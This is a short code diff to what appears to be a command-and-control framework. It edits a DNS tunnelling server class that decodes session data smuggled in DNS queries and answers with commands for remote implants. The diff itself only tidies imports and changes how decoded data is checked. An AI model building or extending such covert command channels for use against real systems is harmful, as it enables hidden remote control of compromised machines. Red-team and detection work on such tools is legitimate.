@@ -6,10 +6,7 @@ import socket
 import struct
 import base64
 import threading
-import time
-import os
 import random
-import string
 from typing import Optional
 from c2.crypto.encryption import create_cipher
 
@@ -78,9 +75,12 @@ class DNSTunnelServer:
                 if len(parts) >= 2:
                     session_id = parts[0]
                     data_encoded = parts[1]
-                    # Decode the data and queue it
+                    # Validate the payload is decodable before answering with a
+                    # command. The received data itself is not stored yet: this
+                    # server only drives the download direction, so a decode
+                    # failure falls through to an empty response.
                     try:
-                        c2_data = base64.b64decode(data_encoded + "==").decode(errors="replace")
+                        base64.b64decode(data_encoded + "==").decode(errors="replace")
                         self._respond_with_command(session_id, data, addr)
                     except Exception:
                         self._respond_empty(data, addr)
